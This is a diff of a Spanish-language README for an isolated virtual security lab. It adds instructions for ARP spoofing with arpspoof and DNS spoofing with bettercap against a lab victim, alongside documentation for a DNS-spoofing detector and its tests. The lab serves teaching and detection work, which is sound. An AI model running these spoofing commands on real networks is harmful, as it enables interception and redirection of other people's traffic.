@@ -147,9 +147,8 @@ flowchart TD
     classDef current fill:#92400e,color:#ffffff,stroke:#fbbf24
     classDef pending fill:#334155,color:#ffffff,stroke:#94a3b8
 
-    class A,B,C,D completed
-    class E,F current
-    class G,H pending
+    class A,B,C,D,E,F,G completed
+    class H current
 ```
 
 **01 Preflight**
@@ -181,8 +180,8 @@ y los servicios del laboratorio.
 
 **07 Snapshot**
 
-Prevé la creación de puntos de restauración para conservar el estado
-inicial validado.
+Crea el punto de restauración `clean-baseline` de cada máquina para conservar
+el estado inicial validado. Es idempotente: omite las máquinas que ya lo tienen.
 
 ## <img src="https://cdn.jsdelivr.net/npm/lucide-static@0.468.0/icons/folder-tree.svg" width="20"> Estructura
 
@@ -310,6 +309,107 @@ Respuesta esperada:
 192.168.56.1
 ```
 
+## <img src="https://cdn.jsdelivr.net/npm/lucide-static@0.468.0/icons/swords.svg" width="20"> Reproducción de ataques
+
+> Ejecutar únicamente dentro de este laboratorio aislado.
+
+Direcciones del laboratorio:
+
+| Máquina | IP | Interfaz interna |
+|---|---|---|
+| Gateway / DNS | `192.168.56.1` | `enp0s8` |
+| Víctima (Ubuntu) | `192.168.56.10` | `enp0s8` |
+| Atacante (Kali) | `192.168.56.20` | `eth1` |
+
+La interfaz de la red experimental es la del segundo adaptador: `enp0s8` en
+Ubuntu y `eth1` en Kali. El primer adaptador (NAT / `eth0`) solo se usa para
+administración, así que **los ataques van sobre la interfaz interna**.
+
+### ARP spoofing (prueba de humo)
+
+En la **víctima**, observa la tabla ARP en vivo:
+
+```bash
+watch -n 1 "ip neigh"
+```
+
+En el **atacante** (Kali), suplanta al gateway frente a la víctima:
+
+```bash
+sudo arpspoof -i eth1 -t 192.168.56.10 192.168.56.1
+```
+
+En la tabla `ip neigh` de la víctima, la MAC asociada a `192.168.56.1`
+(gateway) debe cambiar a la MAC del atacante. Detener con `Ctrl + C`.
+
+### DNS spoofing
+
+En el **atacante** (Kali), con bettercap:
+
+```bash
+sudo bettercap -iface eth1
+```
+
+Dentro de la consola de bettercap, en este orden:
+
+```text
+set arp.spoof.targets 192.168.56.10
+arp.spoof on
+set dns.spoof.domains example.test
+set dns.spoof.address 192.168.56.20
+dns.spoof on
+```
+
+En la **víctima**, comprueba la resolución envenenada:
+
+```bash
+nslookup example.test
+```
+
+Debe devolver la dirección falsa (`192.168.56.20`) en vez de la real
+(`192.168.56.1`). Detener en bettercap con `arp.spoof off` y `dns.spoof off`.
+
+### Evidencias
+
+Guarda las capturas (antes y después de cada ataque) en:
+
+```text
+lab/evidence/arp/   # tabla ip neigh antes y después del ARP spoofing
+lab/evidence/dns/   # nslookup legítimo y envenenado
+```
+
+## <img src="https://cdn.jsdelivr.net/npm/lucide-static@0.468.0/icons/radar.svg" width="20"> Detector de DNS spoofing
+
+El detector vive en `detectores/dns_detector.py` (clase `DetectorDNS`) y usa la
+clase `Alerta` compartida de `sensor/alerta.py`. Señal de detección: para un
+mismo dominio llegan dos respuestas con direcciones distintas dentro de una
+ventana corta de tiempo (3 s por defecto); eso levanta una alerta
+`DNS_SPOOFING` con riesgo 70.
+
+Interfaz acordada con el equipo:
+
+- Constructor: `DetectorDNS(callback_alerta, ventana_segundos=3)`.
+- Método: `procesar(paquete)` por cada paquete capturado.
+
+### Probarlo contra el ataque
+
+En la **víctima**, desde la raíz del proyecto:
+
+```bash
+sudo python3 prueba_dns.py
+```
+
+Repite el ataque de DNS spoofing desde Kali; debe imprimirse la alerta en JSON.
+Si no aparece, confirma con `tcpdump -i enp0s8 port 53` que los paquetes llegan.
+
+### Pruebas unitarias
+
+No necesitan red real: construyen paquetes DNS con Scapy.
+
+```bash
+python -m pytest tests/test_dns_detector.py
+```
+
 ## <img src="https://cdn.jsdelivr.net/npm/lucide-static@0.468.0/icons/camera.svg" width="20"> Restauración
 
 Vagrant permite administrar puntos de restauración mediante VirtualBox.
@@ -332,7 +432,12 @@ Restaurar un snapshot existente:
 vagrant snapshot restore victim clean --no-provision
 ```
 
-La creación automática de snapshots se encuentra pendiente de implementación.
+El pipeline (etapa 07) crea automáticamente el snapshot `clean-baseline` de
+cada máquina. También se puede ejecutar manualmente:
+
+```powershell
+.\manage.ps1 snapshot
+```
 
 ## <img src="https://cdn.jsdelivr.net/npm/lucide-static@0.468.0/icons/refresh-cw.svg" width="20"> Principios
 
@@ -356,14 +461,14 @@ La creación automática de snapshots se encuentra pendiente de implementación.
 - [x] Configuración del servidor DNS.
 - [x] Verificación de idempotencia básica.
 - [x] Implementación de reglas de aislamiento.
-- [ ] Validación integral del aislamiento.
-- [ ] Creación automática de snapshots.
+- [x] Validación integral del aislamiento.
+- [x] Creación automática de snapshots.
 - [ ] Pruebas de reproducibilidad desde cero.
 - [ ] Evidencias experimentales.
 - [ ] Optimización del rendimiento.
 
-Las pruebas de seguridad deben permanecer deshabilitadas hasta completar
-la validación integral del aislamiento.
+Las pruebas de ataque solo se ejecutan dentro de este laboratorio aislado,
+nunca sobre una red externa.
 
 ## <img src="https://cdn.jsdelivr.net/npm/lucide-static@0.468.0/icons/book-open.svg" width="20"> Referencias
 
